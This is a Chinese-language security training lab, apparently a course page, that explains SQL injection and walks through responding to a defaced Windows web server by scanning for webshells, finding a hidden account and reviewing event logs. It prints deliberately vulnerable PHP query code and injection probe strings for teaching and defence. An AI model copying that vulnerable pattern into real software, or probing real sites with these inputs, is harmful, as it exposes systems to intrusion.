+          <td>安全配置错误是最常见的安全问题，这通常是由于不安全的默认配置、不完整的临时配置、开源云存储、错误的 HTTP 标头配置以及包含敏感信息的详细错误信息所造成的。因此，不仅需要对所有的操作系统、框架、库和应用程序进行安全配置，而且必须及时修补和升级它们。</td>
+      </tr>
+      <tr>
+          <td>7</td>
+          <td>跨站脚本（XSS）</td>
+          <td>当应用程序的新网页中包含不受信任的、未经恰当验证或转义的数据时，或者使用可以创建 HTML或JavaScript 的浏览器 API 更新现有的网页时，就会出现 XSS 缺陷。 XSS让攻击者能够在受害者的浏览器中执行脚本，并劫持用户会话、破坏网站或将用户重定向到恶意站点。</td>
+      </tr>
+      <tr>
+          <td>8</td>
+          <td>不安全的反序列化</td>
+          <td>不安全的反序列化会导致远程代码执行。即使反序列化缺陷不会导致远程代码执行，攻击者也可以利用它们来执行攻击，包括：重播攻击、注入攻击和特权升级攻击。</td>
+      </tr>
+      <tr>
+          <td>9</td>
+          <td>使用含有已知漏洞的组件</td>
+          <td>组件（例如：库、框架和其他软件模块）拥有和应用程序相同的权限。如果应用程序中含有已知漏洞的组件被攻击者利用，可能会造成严重的数据丢失或服务器接管。同时，使用含有已知漏洞的组件的应用程序和API可能会破坏应用程序防御、造成各种攻击并产生严重影响。</td>
+      </tr>
+      <tr>
+          <td>10</td>
+          <td>不足的日志记录和监控</td>
+          <td>不足的日志记录和监控，以及事件响应缺失或无效的集成，使攻击者能够进一步攻击系统、保持持续性或转向更多系统，以及篡改、提取或销毁数据。大多数缺陷研究显示，缺陷被检测出的时间超过200天，且通常通过外部检测方检测，而不是通过内部流程或监控检测。</td>
+      </tr>
+  </tbody>
+</table>
+<p>从《OWASP Top 10》可以看出，注入是十大安全漏洞之首，本章节重点介绍SQL注入漏洞，以此为例来进一步了解漏洞。</p>
+<h4 id="1什么是sql注入漏洞">（1）什么是SQL注入漏洞</h4><p>SQL注入漏洞是用户通过浏览器或者其他客户端将恶意SQL语句插入到网站参数中，网站应用程序未经过过滤，将恶意SQL语句带入数据库进行执行，通过数据库获取了敏感的信息或者执行了其他恶意操作。
+SQL注入漏洞可能会造成服务器的数据库信息泄露、数据窃取、网页篡改，甚至可能会造成网站被挂马、服务器被远程控制、被安装后门等。
+下面是一段产生SQL注入的代码。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">$id=$_GET[&#39;id&#39;];
+</span></span><span class="line"><span class="cl">$sql=&#34;SELECT * FROM users WHERE id=$id LIMIT 0,1&#34;;
+</span></span><span class="line"><span class="cl">$result=mysql_query($sql);
+</span></span><span class="line"><span class="cl">$row = mysql_fetch_array($result);
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>Web通过$_GET[‘id’]获取到用户输入的id参数的值，并赋值给id这个变量，id在后面没有经过任何过滤直接拼接到SQL语句中，然后在数据库中执行了此SQL语句。</p>
+</blockquote>
+<p>如果用户提交index.php?id=1 and 1=1，那么后面的SQL语句就变为SELECT * FROM users WHERE id=1 and 1=1 LIMIT 0,1，会有正常的结果返回。
+如果用户提交index.php?id=1 and 1=2，那么后面的SQL语句就变为SELECT * FROM users WHERE id=1 and 1=2 LIMIT 0,1，会有不正常的结果返回。
+而攻击者会提交其他恶意的SQL语句，以实现对网站的入侵。</p>
+<h4 id="2sql注入的类型">（2）SQL注入的类型</h4><p>按照数据类型分为：数字型注入和字符型注入。注入的参数数据类型为数字型时为数字型注入，注入的参数数据类型为字符型时为字符型注入。
+按照服务器返回分为：显错型注入和盲注。注入的过程中程序将获取的信息或者报错信息直接显示在页面中为显错型注入；注入的过程中程序不显示任何的SQL报错信息，只能通过精心构造SQL语句，根据页面的是否正常返回或者返回的时间判断注入的结果，这样的注入为盲注。
+数字型注入就是注入点的数据类型是数字型，没有单引号保护的类型，数字型注入的典型示例代码如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">$id=$_GET[&#39;id&#39;];
+</span></span><span class="line"><span class="cl">$sql=&#34;SELECT * FROM users WHERE id=$id LIMIT 0,1&#34;;
+</span></span><span class="line"><span class="cl">$result=mysql_query($sql);
+</span></span><span class="line"><span class="cl">$row = mysql_fetch_array($result);
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>在WHERE id=$id这个SQL语句中，$id变量没有用单引号或者双引号，而是直接拼接到了后面，这就是典型的数字型注入。</p>
+</blockquote>
+<p>在判断数字型注入时，可以采取以下方法：
+（1）输入单引号，不正常返回。
+如果用户提交index.php?id=1’，那么后面的SQL语句就变为SELECT * FROM users WHERE id=1’ LIMIT 0,1，SQL语句本身存在语法错误，不会有正常的结果返回。
+（2）输入and 1=1，正常返回。
+如果用户提交index.php?id=1 and 1=1，那么后面的SQL语句就变为SELECT * FROM users WHERE id=1 and 1=1 LIMIT 0,1，会有正常的结果返回。
+（3）输入and 1=2，不正常返回。
+如果用户提交index.php?id=1 and 1=2，那么后面的SQL语句就变为SELECT * FROM users WHERE id=1 and 1=2 LIMIT 0,1，会有不正常的结果返回。
+数字型注入的注入点主要通过上面三个语句来判断，如果输入的返回结果跟上面符合，说明测试语句中的恶意SQL语句被带入数据库中并且成功执行，那就可能存在注入。具体有没有注入，是否可以通过注入获取到有效信息，还需要大量的测试来验证。
+字符型注入就是注入点的数据类型是字符型，字符型注入跟数字型注入的区别就是字符型注入要进行前后单引号的闭合，字符型注入的典型示例代码如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">$id=$_GET[&#39;id&#39;];
+</span></span><span class="line"><span class="cl">$sql=&#34;SELECT * FROM users WHERE id=&#39;$id&#39; LIMIT 0,1&#34;;
+</span></span><span class="line"><span class="cl">$result=mysql_query($sql);
+</span></span><span class="line"><span class="cl">$row = mysql_fetch_array($result);
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p>这个示例代码跟数字型注入的代码基本一致，只是在后面SQL语句拼接中WHERE id=&lsquo;id&rsquo;，id多了一对单引号，$id就会是字符型数据，这样就是典型的字符型注入。</p>
+</blockquote>
+<p>在判断字符型注入时，可以采取以下方法：
+（1）输入单引号，不正常返回。
+如果用户提交index.php?id=1’，那么后面的SQL语句就变为SELECT * FROM users WHERE id=1’ LIMIT 0,1，SQL语句本身存在语法错误，会有不正常的结果返回。
+（2）输入’ and ‘1’=‘1，正常返回。
+如果用户提交index.php?id=1’ and ‘1’=‘1，那么后面的SQL语句就变为SELECT * FROM users WHERE id=‘1’ and ‘1’=‘1’ LIMIT 0,1，会有正常的结果返回。
+（3）输入’ and ‘1’=‘2，不正常返回。
+如果用户提交index.php?id=1’ and ‘1’=&lsquo;2，那么后面的SQL语句就变为 SELECT * FROM users WHERE id=‘1’ and ‘1’=‘2’ LIMIT 0,1，会有不正常的结果返回。
+字符型注入的注入点主要通过上面三个语句来判断，如果输入的返回结果跟上面符合，说明测试语句中的恶意SQL语句被带入数据库中并且成功执行，那就可能存在注入。具体有没有注入，是否可以通过注入获取到有效信息，还需要大量的测试来验证。</p>
+<h3 id="14-漏洞扫描概述">14. 漏洞扫描概述</h3><p>漏洞扫描是指基于漏洞数据库，通过扫描等手段对指定的远程或者本地计算机系统的安全脆弱性进行检测，发现可利用漏洞的一种安全检测（渗透攻击）行为。
+漏洞扫描会对信息系统内的网络设备、操作系统、应用软件、中间件和服务等进行安全漏洞识别。目前市面上对漏洞扫描器的分类主要分为三种：Web漏洞扫描、系统漏洞扫描和数据库漏洞扫描。本章节主要介绍Web漏洞扫描。</p>
+<h2 id="实验原理">【实验原理】</h2><p>登录服务器查看网站信息，判定网页是否被篡改、并对服务器系统及其日志进行排查、对网站进行漏洞扫描并对扫描的漏洞进行验证。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows server 2016 两台。</li>
+</ul>
+<h2 id="实验目标">【实验目标】</h2><ul>
+<li>判定网页被篡改。</li>
+<li>对系统及其日志进行排查。</li>
+<li>对网站进行漏洞扫描并对扫描的漏洞进行验证。</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-273551bbfe3b.webp">
+    <img src="/images/emergency/em-273551bbfe3b.webp"
+         alt="64c86e6dca93a"
+         
+         loading="lazy" decoding="async" width="881" height="281"/>
+</a></p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-判定网页被篡改">1. 判定网页被篡改</h3><p>（1） 确认网站基本信息：在客户端浏览器中输入域名“www.any.com”，发现该网站大部分页面均为静态页面（html页面）。选择【文件下载】菜单，在【下载搜索】的搜索框输入1，单击【搜索】按钮，进入如图所示页面。利用网站-资源下载中的搜索功能发现，其为php程序编写的网站。经过与客户（网站管理者）沟通了解，网站采用了Apache + PHP + MySQL搭建。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-532ac5effece.webp">
+    <img src="/images/emergency/em-532ac5effece.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 19"
+         
+         loading="lazy" decoding="async" width="1311" height="729"/>
+</a></p>
+<p>（2） 利用搜索引擎确认网页篡改：在百度中输入“site:.any.com 六盒彩”，查看篡改页面的URL。
+注：由于实验环境在实训平台中，无法被互联网搜索引擎搜索到，为达到教学效果，可以在百度搜索引擎中输入“site:.edu.cn 六盒彩”，若无条件可跳过此步骤，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e9c89d06df1a.webp">
+    <img src="/images/emergency/em-e9c89d06df1a.webp"
+         alt="64a275758d472"
+         
+         loading="lazy" decoding="async" width="888" height="389"/>
+</a></p>
+<p>（3） 本地确认网页篡改：在客户端浏览器中输入URL：www.any.com/art/0bzFKg83114156.html（假设前面搜索到的篡改页面URL为此），显示如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b96559c2c8d4.webp">
+    <img src="/images/emergency/em-b96559c2c8d4.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 21"
+         
+         loading="lazy" decoding="async" width="1256" height="653"/>
+</a></p>
+<p>查看该页面，经过跟客户（网站管理者）确认为篡改页面。
+（4） 登录服务器查看：登录网站服务器，进入网站art目录（C:\www\htdocs\art），如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4b34ce0b1a72.webp">
+    <img src="/images/emergency/em-4b34ce0b1a72.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 22"
+         
+         loading="lazy" decoding="async" width="994" height="678"/>
+</a></p>
+<p>经确认，此目录下共有631个页面，皆为篡改页面。
+（5） 确认篡改时间：查看art目录属性，如图所示，发现该文件夹是在2023年6月17日被篡改。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c648650de511.webp">
+    <img src="/images/emergency/em-c648650de511.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 23"
+         
+         loading="lazy" decoding="async" width="491" height="715"/>
+</a></p>
+<p>注：在确认篡改时间过程中，尽量依据文件夹的时间，而不要依据文件的时间；
+（6）如果不修改文件的内容，只修改文件名，文件的创建时间也不会发生变化（如图所示，文件的时间皆为2018年3月20日）；
+在NTFS文件系统中，文件的上传、复制都会引起文件夹的时间变化。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8f83ef392c4f.webp">
+    <img src="/images/emergency/em-8f83ef392c4f.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 24"
+         
+         loading="lazy" decoding="async" width="925" height="677"/>
+</a></p>
+<p>（7） 确认篡改范围：进入网站根目录，查看其他文件夹是否被篡改。经查看，发现名为mulu文件夹里面的内容也被篡改，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e8a65b3d025b.webp">
+    <img src="/images/emergency/em-e8a65b3d025b.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 25"
+         
+         loading="lazy" decoding="async" width="793" height="675"/>
+</a></p>
+<p>mulu文件夹内容</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-fdd789f900ad.webp">
+    <img src="/images/emergency/em-fdd789f900ad.webp"
+         alt="网站篡改应急响应：1. 判定网页被篡改 配图 26"
+         
+         loading="lazy" decoding="async" width="929" height="676"/>
+</a></p>
+<p>经确认，在2023年6月17日，攻击者篡改了两个目录，分别是art目录（含631个篡改页面）和mulu目录（含431个篡改页面）。此篡改并非是篡改网站已有内容，而是新增了大量非法页面。</p>
+<h3 id="2-进行webshell扫描">2. 进行WebShell扫描</h3><p>（1） 检查环境准备：在进行WebShell扫描前，需准备好检查的环境：</p>
+<blockquote>
+<p>将网站代码同步到测试服务器中，在测试服务器进行安全检查，避免对真实业务系统造成影响；
+如果没有测试服务器，可以将网站代码打包下载到客户指定的服务器或客户端进行，避免网站源代码泄露（如果源代码量太大，可以将特定后缀的文件进行打包检查，如针对PHP网站，可以将网站内所有的PHP文件打包）；
+如果要在服务器端检测，需经过用户同意，并对检查的过程进行详细记录。</p>
+</blockquote>
+<p>（2） 使用D盾进行WebShell扫描：进入服务器，打开D盾，单击【自定义扫描】按钮，在【浏览文件夹】对话框中选择要扫描的网站目录：C:\www\htdocs，单击【确定】按钮，开始扫描，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e9d2cc77779a.webp">
+    <img src="/images/emergency/em-e9d2cc77779a.webp"
+         alt="网站篡改应急响应：2. 进行WebShell扫描 配图 27"
+         
+         loading="lazy" decoding="async" width="1008" height="769"/>
+</a></p>
+<p>（3） 扫描结果查看：D盾扫描结果会直接呈现在当前页面中，如图所示。扫描出来的结果并不一定是真实的WebShell，可能存在误报（将正常的网站程序文件误认为是WebShell），所以需要对每一个扫描出来的文件进行人工确认。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-089a21eda86a.webp">
+    <img src="/images/emergency/em-089a21eda86a.webp"
+         alt="网站篡改应急响应：2. 进行WebShell扫描 配图 28"
+         
+         loading="lazy" decoding="async" width="1011" height="771"/>
+</a></p>
+<p>（4） 人工确认：确认方式一
+【选中想要查看的文件】→【右击】→【查看文件】选项，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c4f3f98aa502.webp">
+    <img src="/images/emergency/em-c4f3f98aa502.webp"
+         alt="网站篡改应急响应：2. 进行WebShell扫描 配图 29"
+         
+         loading="lazy" decoding="async" width="1003" height="583"/>
+</a></p>
+<p>（5）对打开的文件进行确认，查看是否是WebShell，如图：ecode.php是一个加密文件。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ffd237b2cdd5.webp">
+    <img src="/images/emergency/em-ffd237b2cdd5.webp"
+         alt="网站篡改应急响应：2. 进行WebShell扫描 配图 30"
+         
+         loading="lazy" decoding="async" width="1180" height="602"/>
+</a></p>
+<p>（6）如果不熟悉程序语言，也可以通过文件中的注释来进行判断，如图：1.php注释中写到“本程序可以扫描指定目录的所有文件，进行内容替换。可用于被批量挂马的删除以及批量更新页面某些内容”。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-79ecfe21fd1a.webp">
+    <img src="/images/emergency/em-79ecfe21fd1a.webp"
+         alt="网站篡改应急响应：2. 进行WebShell扫描 配图 31"
+         
+         loading="lazy" decoding="async" width="1178" height="604"/>
+</a></p>
+<p>（7）确认方式二：在浏览器中输入WebShell路径（www.any.com/ecode.php），打开WebShell，查看页面特征（通常WebShell带有登录页面），如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-137dceb566de.webp">
+    <img src="/images/emergency/em-137dceb566de.webp"
+         alt="网站篡改应急响应：2. 进行WebShell扫描 配图 32"
+         
+         loading="lazy" decoding="async" width="932" height="118"/>
+</a></p>
+<p>（8） 检查其他文件
+基于D盾的扫描结果，利用如上的方法，逐个判断其他文件是否为WebShell，最终发现ReferenceHelper.php文件是正常文件（误报为WebShell）。
+备注：采用工具扫描WebShell，不仅有误报，还有漏报（是WebShell，但未检查出）。所以，尽可能采用多个WebShell扫描工具进行检查或配合日志分析等技术对WebShell进行扫描，避免漏报。
+（9） 清理WebShell
+发现的WebShell，不要直接删除，需对文件进行备份后再删除，一是为方便后续调查取证，二是为避免误删导致网站受到影响（有些WebShell代码是插入到正常页面中）。</p>
+<h3 id="3-对系统进行排查">3. 对系统进行排查</h3><p>（1） 查看系统基本信息
+在进行系统排查时，首先要对主机系统信息进行基本排查，方便对被入侵的主机有一个初步的了解。通常有两种方式可以查看系统的基本信息。
+a. 进入服务器，右击【此电脑】，在快捷菜单中选择【属性】，如图展示的是系统的基本信息，可获知Windows版本信息、系统类型和内存信息等。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e2398e8804d9.webp">
+    <img src="/images/emergency/em-e2398e8804d9.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 33"
+         
+         loading="lazy" decoding="async" width="354" height="351"/>
+</a></p>
+<p>b. 系统基本信息</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ea3180e16faa.webp">
+    <img src="/images/emergency/em-ea3180e16faa.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 34"
+         
+         loading="lazy" decoding="async" width="1312" height="686"/>
+</a></p>
+<p>c. 使用msinfo32.exe查看：查看系统信息也可以使用Microsoft自带的msinfo32.exe工具，它是Microsoft Windows NT诊断工具（Winmsd.exe）的更新版本。此工具可以全面查看硬件、系统组件和软件环境内的各种信息。
+在命令行中输入命令：msinfo32，打开系统信息窗口，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b9226f5a3682.webp">
+    <img src="/images/emergency/em-b9226f5a3682.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 35"
+         
+         loading="lazy" decoding="async" width="1330" height="722"/>
+</a></p>
+<p>（2） 排查可疑用户：
+网站被入侵后，黑客为了方便远程控制服务器，可能会建立相关账户。黑客创建账户的方法主要有以下几种。</p>
+<blockquote>
+<p>直接创建一个新的账户，有时候为了混淆视听，新账户的名词与系统常用的名词相似；
+激活一个系统默认账户（guest通常为默认账户，默认处于禁用状态），并将该账户提升为管理员权限；
+创建一个隐藏账户，即在账户后面加$符号。</p>
+</blockquote>
+<p>在Windows下查看用户的方式有多种方法，如在命令行下查看，在图形界面下查看，利用注册表查看，利用wmic方式查看等。在实际工作中，掌握以下两种方式即可。</p>
+<p>a. 在命令行下查看：在命令行下查看操作系统当前账户使用的命令：net user，如图所示。注意：此方法无法看到隐藏账户。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-04ac6374bdf1.webp">
+    <img src="/images/emergency/em-04ac6374bdf1.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 36"
+         
+         loading="lazy" decoding="async" width="799" height="323"/>
+</a></p>
+<p>b. 如果想要查看某个用户的详细信息，如查看admin用户的详细信息，可以使用命令：net user admin，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c61412032620.webp">
+    <img src="/images/emergency/em-c61412032620.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 37"
+         
+         loading="lazy" decoding="async" width="447" height="544"/>
+</a></p>
+<p>c. 在图形界面下查看：打开【计算机管理】窗口，打开【本地用户和组】→【用户】，可以直接查看当前系统的所有账户，包括隐藏账户。如图所示，用户hack$就是一个隐藏账户。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f9c4feb5cba4.webp">
+    <img src="/images/emergency/em-f9c4feb5cba4.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 38"
+         
+         loading="lazy" decoding="async" width="803" height="459"/>
+</a></p>
+<p>（3） 排查可疑进程:
+a. 看见进程的方式有多种，最简单的是右击任务栏，在快捷菜单中选择【启动任务管理器】选项，如图所示，展示了当前系统进程信息，包括进程的CPU等。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-9aeeee2b21d0.webp">
+    <img src="/images/emergency/em-9aeeee2b21d0.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 39"
+         
+         loading="lazy" decoding="async" width="774" height="691"/>
+</a></p>
+<p>b. 使用PCHunter查看，打开PCHunter，选择【进程】选项卡，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-464fe2d05a82.webp">
+    <img src="/images/emergency/em-464fe2d05a82.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 40"
+         
+         loading="lazy" decoding="async" width="1041" height="673"/>
+</a></p>
+<p>c. 在界面任意处右击，在快捷菜单中选择【校验所有数字签名】选项，会按照不同的颜色（数字签名的情况）进行排列，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-73d8dbfacd33.webp">
+    <img src="/images/emergency/em-73d8dbfacd33.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 41"
+         
+         loading="lazy" decoding="async" width="1042" height="673"/>
+</a></p>
+<p>d. 重点排查红色的进程，排查的方式可以通过百度搜索该进程名，或者将文件提交到在线杀毒软件进行分析。如图中，IMDCSC.exe进程可疑，选中该进程并右击，在快捷菜单中选择【定位到进程文件】选项打开恶意软件所在的目录。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-68b5ecd774ad.webp">
+    <img src="/images/emergency/em-68b5ecd774ad.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 42"
+         
+         loading="lazy" decoding="async" width="1045" height="675"/>
+</a></p>
+<p>e. 如图所示定位到进程程序的所在位置。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-742874540b53.webp">
+    <img src="/images/emergency/em-742874540b53.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 43"
+         
+         loading="lazy" decoding="async" width="988" height="256"/>
+</a></p>
+<p>f. 如图所示，打开VirSCAN.org多引擎在线病毒扫描网站（当前支持47款杀毒引擎，URL为https://www.virscan.org），将该文件上传扫描即可。（该步骤仅供学习无需操作）</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-1e117ba09c87.webp">
+    <img src="/images/emergency/em-1e117ba09c87.webp"
+         alt="64a2a3f4b7278"
+         
+         loading="lazy" decoding="async" width="888" height="445"/>
+</a></p>
+<p>（4） 排查可疑端口
+a. 在命令行下输入命令：netstat -ano，查看当前本地连接情况，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c48f8a09e4e7.webp">
+    <img src="/images/emergency/em-c48f8a09e4e7.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 45"
+         
+         loading="lazy" decoding="async" width="789" height="583"/>
+</a></p>
+<p>b. 重点排查本地随机端口连接远程随机端口的连接，如图显示192.168.1.3的49671端口正在连接192.168.1.2的1604端口，该连接的PID是4228（PID根据实际情况而定）。</p>
+<p>输入命令tasklist |findstr 4228，定位是哪个进程在执行该连接，发现该进程是IMDCSC.exe，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e8bed60a82d1.webp">
+    <img src="/images/emergency/em-e8bed60a82d1.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 46"
+         
+         loading="lazy" decoding="async" width="737" height="73"/>
+</a></p>
+<p>c. 也可以使用PCHunter查看，选择【网络】选项→选择【端口】选项，可直接查看当前连接对应的进程路径，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d8498c784eec.webp">
+    <img src="/images/emergency/em-d8498c784eec.webp"
+         alt="网站篡改应急响应：3. 对系统进行排查 配图 47"
+         
+         loading="lazy" decoding="async" width="1042" height="673"/>
+</a></p>
+<h3 id="4-对日志进行排查">4. 对日志进行排查</h3><p>（1） 排查创建用户的行为
+a. 依次查看【开始菜单】→【Windows管理工具】→【计算机管理】→【事件查看器】→【Windows日志】→【安全】，查看Windows系统安全日志，单击右侧列表中的【筛选当前日志】选项，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5ddfdad07ea4.webp">
+    <img src="/images/emergency/em-5ddfdad07ea4.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 48"
+         
+         loading="lazy" decoding="async" width="1267" height="851"/>
+</a></p>
+<p>b. 在【筛选当前日志】对话框中的【事件ID】处，输入4720，单击【确定】按钮，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-fc546f036309.webp">
+    <img src="/images/emergency/em-fc546f036309.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 49"
+         
+         loading="lazy" decoding="async" width="629" height="641"/>
+</a></p>
+<p>c. 发现当前系统下存在多条4720事件（创建用户日志），如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-556ad3cae653.webp">
+    <img src="/images/emergency/em-556ad3cae653.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 50"
+         
+         loading="lazy" decoding="async" width="530" height="151"/>
+</a></p>
+<p>d. 双击第一条日志，打开【事件属性】对话框，发现在2023年6月17日15:40:26，Administrator用户创建了一个隐藏账户（hack$），如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-cc87da821ebc.webp">
+    <img src="/images/emergency/em-cc87da821ebc.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 51"
+         
+         loading="lazy" decoding="async" width="821" height="707"/>
+</a></p>
+<p>根据上述，依次排查其他日志。
+（2） 排查登录失败日志
+a. 在【筛选当前日志】对话框中的【事件ID】处，输入4625，单击【确定】按钮，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e26bab21db6c.webp">
+    <img src="/images/emergency/em-e26bab21db6c.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 52"
+         
+         loading="lazy" decoding="async" width="629" height="639"/>
+</a></p>
+<p>b. 发现在同一相近时间段内，有大量登录失败的日志，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f646df836b3d.webp">
+    <img src="/images/emergency/em-f646df836b3d.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 53"
+         
+         loading="lazy" decoding="async" width="601" height="366"/>
+</a></p>
+<p>c. 双击一个日志，打开【事件属性】对话框，发现是Administrator用户登录失败，如图。逐个查看登录失败的日志，大多都是Administrator用户登录失败，怀疑攻击者在进行远程暴力破解Administrator用户的密码。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e8210c8782ee.webp">
+    <img src="/images/emergency/em-e8210c8782ee.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 54"
+         
+         loading="lazy" decoding="async" width="821" height="703"/>
+</a></p>
+<p>（3） 排查登录成功的日志
+a. 在【筛选当前日志】对话框中的【事件ID】处，输入4624，单击【确定】按钮，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e377d1aeaba4.webp">
+    <img src="/images/emergency/em-e377d1aeaba4.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 55"
+         
+         loading="lazy" decoding="async" width="628" height="641"/>
+</a></p>
+<p>b. 发现账户（hack$）在2023年6月17日15:49:22登录成功，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7312f5846dd1.webp">
+    <img src="/images/emergency/em-7312f5846dd1.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 56"
+         
+         loading="lazy" decoding="async" width="820" height="707"/>
+</a></p>
+<p>（4） 排查注销成功的日志
+a. 在【筛选当前日志】对话框中的【事件ID】处，输入4634，单击【确定】按钮，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ed07e85d9aae.webp">
+    <img src="/images/emergency/em-ed07e85d9aae.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 57"
+         
+         loading="lazy" decoding="async" width="630" height="642"/>
+</a></p>
+<p>b. 发现当前有多条注销成功的事件，依次查看每个日志，查找hack$用户的注销日志，如图所示。</p>
+<p>c. 最终发现，hack$用户在2023年6月17日17:09:38注销登录，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-1fa170780ad2.webp">
+    <img src="/images/emergency/em-1fa170780ad2.webp"
+         alt="网站篡改应急响应：4. 对日志进行排查 配图 58"
+         
+         loading="lazy" decoding="async" width="822" height="705"/>
+</a></p>
+<p>基于上述过程，可大体预测出黑客可能的攻击流程为：攻击者在2023年6月17日15点多，对Administrator账户进行了暴力破解，暴力破解后，在17日15:40:26，使用Administrator账户创建了隐藏账户hack，随后hack在17日15:49:22远程登录了操作系统，并于17日17:09:38注销登录。</p>
